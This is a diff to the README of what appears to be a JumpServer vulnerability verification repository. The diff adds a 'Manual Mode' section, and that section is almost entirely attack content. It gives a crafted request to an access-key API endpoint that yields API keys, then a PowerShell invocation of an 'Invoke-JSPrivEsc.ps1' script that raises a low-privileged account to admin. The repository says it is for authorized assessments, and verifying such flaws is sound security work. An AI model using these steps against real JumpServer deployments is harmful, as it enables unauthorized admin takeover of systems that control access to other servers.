@@ -136,6 +136,20 @@ No additional user interaction is required.
 
 This repository provides a controlled vulnerability verification workflow for authorized JumpServer security assessments.
 
+### Manual Mode
+1. Send this request to get `AccessKeyID` and `AccessKeySecret`
+```text
+http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=create
+```
+2. Use the following command to escalate a low-user privilege to `admin`
+```powershell
+.\Invoke-JSPrivEsc.ps1 `
+        -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
+        -AccessKeyID "ID" ` #(ex. 22268d1a-3fdf-4a76-8a4d-f7fef99ddb56)
+        -AccessKeySecret "SECRET" ` #(ex. upe8ME9pAa3UyhiFXwzXH2Aou1rRjklfYPfU)
+        -TargetUsername "Target_LOW_Privileged_ACCOUNT"
+```
+
 ### Test Environment
 
 Recommended environment:
